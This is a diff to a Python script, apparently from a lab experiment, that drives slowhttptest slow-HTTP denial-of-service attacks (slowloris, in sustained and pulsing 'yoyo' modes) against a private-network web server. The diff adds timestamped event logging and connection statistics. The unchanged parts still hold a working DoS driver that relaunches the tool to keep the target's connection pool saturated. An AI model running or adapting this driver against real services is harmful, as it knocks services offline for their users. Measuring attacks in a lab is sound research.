@@ -25,9 +25,20 @@
 #   edos_attacker.py --mode yoyo --target 192.168.100.10 --port 80 \
 #       --test slowloris --conns 200 --rate 50 --interval 10 \
 #       --pulse-on 20 --pulse-off 20
+#
+# Instrumentation (audit C6/M5): every phase change and every slowhttptest
+# launch/exit is written with real timestamps to /home/attack_events.csv
+# (epoch,iso,attacker,event,detail), so the analysis uses the phases that
+# actually happened instead of reconstructing them from PULSE_ON/PULSE_OFF.
+# Logging only: the attack timing and strength are unchanged.
 
 import argparse
+import csv
+import datetime
+import os
+import re
 import signal
+import socket
 import subprocess
 import sys
 import time
@@ -44,7 +55,7 @@ def ensure_installed():
     if subprocess.run("which slowhttptest", shell=True,
                       capture_output=True).returncode == 0:
         return
-    sys.stderr.write("[attacker] installing slowhttptest...\n")
+    sys.stderr.write(f"[attacker] {_iso(time.time())} installing slowhttptest...\n")
     sys.stderr.flush()
     # The base image ships a dead third-party APT source (bintray/seafile) that
     # makes `apt-get update` exit non-zero. Drop it, and DON'T gate the install
@@ -56,7 +67,8 @@ def ensure_installed():
         shell=True, capture_output=True)
     if subprocess.run("which slowhttptest", shell=True,
                       capture_output=True).returncode != 0:
-        sys.stderr.write("[attacker] WARNING: slowhttptest install failed\n")
+        sys.stderr.write(f"[attacker] {_iso(time.time())} WARNING: "
+                         "slowhttptest install failed\n")
         sys.stderr.flush()
 
 
@@ -84,15 +96,76 @@ def build_cmd(args, duration):
 # which left us blind to WHY the tool ended early). Read it to diagnose runs.
 SLOWHTTPTEST_LOG = '/home/slowhttptest.log'
 
+# Structured event log, one row per event. event is one of
+# start | pulse_on | pulse_off | launch | exit | stop. epoch is the reference
+# time (seconds since 1970 UTC, independent of the container timezone); iso is
+# the same instant in the container's local time, for people.
+EVENTS_CSV = '/home/attack_events.csv'
+EVENTS_HEADER = ['epoch', 'iso', 'attacker', 'event', 'detail']
+ATTACKER_NAME = socket.gethostname()
 
-def run_once(cmd, duration):
+
+def _iso(epoch):
+    return datetime.datetime.fromtimestamp(epoch).astimezone().isoformat(
+        timespec='milliseconds')
+
+
+def log_event(event, detail='', say=None):
+    # Append one row to EVENTS_CSV and a timestamped line to stderr
+    # (attacker.log; `say` replaces the default "event detail" text there).
+    # Never raises: logging must not stop the attack.
+    now = time.time()
+    try:
+        new = (not os.path.exists(EVENTS_CSV)
+               or os.path.getsize(EVENTS_CSV) == 0)
+        with open(EVENTS_CSV, 'a', newline='') as f:
+            w = csv.writer(f)
+            if new:
+                w.writerow(EVENTS_HEADER)
+            w.writerow([f"{now:.3f}", _iso(now), ATTACKER_NAME, event, detail])
+    except OSError:
+        pass
+    text = say if say is not None else f"{event} {detail}".rstrip()
+    sys.stderr.write(f"[attacker] {_iso(now)} {text}\n")
+    sys.stderr.flush()
+
+
+_STAT_RE = {k: re.compile(k + r':\s*(\d+)')
+            for k in ('connected', 'closed', 'error')}
+_ANSI_RE = re.compile(r'\x1b\[[0-9;]*[A-Za-z]')
+
+
+def _slowhttptest_stats(offset):
+    # Best effort: slowhttptest prints periodic status blocks
+    # ("connected: N", "closed: N", "error: N") into SLOWHTTPTEST_LOG. Read
+    # what this run appended and return the peak and the last values.
+    try:
+        with open(SLOWHTTPTEST_LOG, 'r', errors='replace') as f:
+            f.seek(offset)
+            text = _ANSI_RE.sub('', f.read())
+    except OSError:
+        return ''
+    out = []
+    for key, rx in _STAT_RE.items():
+        vals = [int(v) for v in rx.findall(text)]
+        if vals:
+            if key == 'connected':
+                out.append(f"max_connected={max(vals)}")
+            out.append(f"last_{key}={vals[-1]}")
+    return ' '.join(out)
+
+
+def run_once(cmd, duration, conns=None):
     # Returns True if slowhttptest exited on its own before the deadline, False
     # if we stopped it because the deadline was reached. The caller uses this to
     # decide whether to relaunch (sustained mode).
     with open(SLOWHTTPTEST_LOG, 'a') as log:
-        log.write(f"\n[attacker] === run: {cmd} (deadline {duration}s) ===\n")
+        log.write(f"\n[attacker] {_iso(time.time())} === run: {cmd} "
+                  f"(deadline {duration}s) ===\n")
         log.flush()
+        offset = log.tell()
         proc = subprocess.Popen(cmd, shell=True, stdout=log, stderr=log)
+        log_event('launch', f"pid={proc.pid} conns={conns} deadline_s={duration}")
         deadline = time.time() + duration
         while time.time() < deadline and proc.poll() is None:
             time.sleep(0.5)
@@ -104,9 +177,13 @@ def run_once(cmd, duration):
             except subprocess.TimeoutExpired:
                 proc.kill()
         else:
-            log.write(f"[attacker] slowhttptest exited early "
+            log.write(f"[attacker] {_iso(time.time())} slowhttptest exited early "
                       f"(rc={proc.returncode})\n")
             log.flush()
+    reason = 'early' if exited_early else 'deadline'
+    stats = _slowhttptest_stats(offset)
+    log_event('exit', f"pid={proc.pid} rc={proc.returncode} reason={reason} "
+                      f"conns={conns} {stats}".rstrip())
     return exited_early
 
 
@@ -128,12 +205,27 @@ def main():
     parser.add_argument('--read-win-lo', type=int, default=512)
     parser.add_argument('--read-win-hi', type=int, default=1024)
     parser.add_argument('--read-bytes', type=int, default=32)
+    # Name written in attack_events.csv (default: the container hostname).
+    parser.add_argument('--name', default=None)
     args = parser.parse_args()
 
-    # Clean shutdown when the orchestrator kills us.
-    signal.signal(signal.SIGTERM, lambda *_: sys.exit(0))
+    global ATTACKER_NAME
+    if args.name:
+        ATTACKER_NAME = args.name
 
+    # Clean shutdown when the orchestrator kills us.
+    def _on_sigterm(*_):
+        log_event('stop', 'reason=sigterm')
+        sys.exit(0)
+    signal.signal(signal.SIGTERM, _on_sigterm)
+
+    t_install = time.time()
     ensure_installed()
+    log_event('start',
+              f"mode={args.mode} test={args.test} conns={args.conns} "
+              f"rate={args.rate} pulse_on={args.pulse_on} "
+              f"pulse_off={args.pulse_off} duration={args.duration} "
+              f"install_s={time.time() - t_install:.1f}")
 
     if args.mode == 'sustained':
         # Keep the pool saturated for the whole experiment. Ideally a single long
@@ -146,26 +238,32 @@ def main():
         total = args.duration if args.duration > 0 else 86400
         deadline = time.time() + total
         attempt = 0
+        # Sustained mode is one long ON phase; recorded as such so the analysis
+        # treats both modes the same way.
+        log_event('pulse_on', 'sustained', say='pulse ON (sustained)')
         while time.time() < deadline:
             remaining = int(deadline - time.time())
             if remaining <= 0:
                 break
             attempt += 1
-            sys.stderr.write(f"[attacker] sustained run #{attempt} "
-                             f"({remaining}s left)\n")
+            sys.stderr.write(f"[attacker] {_iso(time.time())} sustained run "
+                             f"#{attempt} ({remaining}s left)\n")
             sys.stderr.flush()
             exited_early = run_once(build_cmd(args, duration=remaining),
-                                    duration=remaining)
+                                    duration=remaining, conns=args.conns)
             if not exited_early:
                 # Held the connections until the deadline: we're done.
                 break
             # Exited early: back off briefly so a target that refuses instantly
             # can't spin us in a tight loop, then relaunch for the time left.
             time.sleep(1)
+        log_event('pulse_off', 'sustained', say='pulse OFF (sustained)')
+        log_event('stop', 'reason=duration_elapsed')
     else:  # yoyo
+        cycle = 0
         while True:
-            sys.stderr.write("[attacker] pulse ON\n")
-            sys.stderr.flush()
+            cycle += 1
+            log_event('pulse_on', f"cycle={cycle}", say='pulse ON')
             # Hold the pulse for the WHOLE pulse_on. The backend (Apache
             # mod_reqtimeout) severs slow connections after ~20s and slowhttptest
             # then exits; without relaunching, a "60s" pulse lasted only ~20s.
@@ -175,11 +273,10 @@ def main():
                 if remaining <= 0:
                     break
                 if not run_once(build_cmd(args, duration=remaining),
-                                duration=remaining):
+                                duration=remaining, conns=args.conns):
                     break          # held the connections until the deadline
                 time.sleep(1)      # exited early: relaunch for the time left
-            sys.stderr.write("[attacker] pulse OFF\n")
-            sys.stderr.flush()
+            log_event('pulse_off', f"cycle={cycle}", say='pulse OFF')
             time.sleep(args.pulse_off)
 
 
